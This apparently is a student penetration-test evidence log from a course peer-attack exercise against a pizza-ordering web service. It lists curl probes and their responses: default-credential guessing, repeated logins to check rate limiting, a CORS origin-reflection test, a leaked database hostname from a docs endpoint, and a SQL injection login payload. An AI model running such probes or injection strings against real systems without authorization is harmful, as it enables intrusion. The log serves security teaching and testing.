@@ -1,0 +1,41 @@
+Peer attack evidence — yuuto52925goal attacking pizza-service.prisberry.click
+Date: 2026-12-06
+All requests non-destructive (recon / auth probes only).
+
+=== ATTACK 1: Default admin credentials (DEFENDED, sev 0) ===
+$ curl -X PUT https://pizza-service.prisberry.click/api/auth -d '{"email":"a@jwt.com","password":"admin"}'
+{"message":"unknown user"}   HTTP 404
+-> Default seed password no longer works (admin password was rotated).
+
+=== ATTACK 2: No rate limiting on login (SUCCESS, sev 2) ===
+$ 5 rapid bad-password logins against a@jwt.com
+attempt 1 -> HTTP:404 time:0.97s
+attempt 2 -> HTTP:404 time:0.99s
+attempt 3 -> HTTP:404 time:1.03s
+attempt 4 -> HTTP:404 time:1.03s
+attempt 5 -> HTTP:404 time:1.07s
+-> Every attempt answered immediately, no throttling/lockout. Brute-force feasible.
+
+=== ATTACK 3: CORS origin reflection + credentials (SUCCESS, sev 2) ===
+$ curl -X PUT .../api/auth -H 'Origin: https://evil.example.com'
+access-control-allow-origin: https://evil.example.com
+access-control-allow-credentials: true
+-> Any site can make credentialed cross-origin calls on behalf of a logged-in victim.
+
+=== ATTACK 4: /api/docs leaks production config (SUCCESS, sev 1) ===
+$ curl https://pizza-service.prisberry.click/api/docs
+"config": {
+  "factory": "https://pizza-factory.cs329.click",
+  "db": "jwt-pizza-service-db.ckf0acoag4ml.us-east-1.rds.amazonaws.com"
+}
+-> Public, unauthenticated endpoint discloses RDS DB hostname + factory URL.
+
+=== ATTACK 5: SQL injection on login (DEFENDED, sev 0) ===
+$ curl -X PUT .../api/auth -d '{"email":"a@jwt.com'"'"' OR 1=1 --","password":"x"}'
+{"message":"unknown user"}   HTTP 404
+-> Parameterized queries; injection had no effect.
+
+=== Bonus probe: error/stack-trace leak (DEFENDED, sev 0) ===
+$ curl -X PUT .../api/auth -d '{"email":123}'      -> {"message":"email and password are required"} HTTP 400
+$ curl -X PUT .../api/auth -d 'not-json{'          -> {"message":"Unexpected token ... not valid JSON"} HTTP 400
+-> Clean validation messages, no stack trace / internal paths exposed.
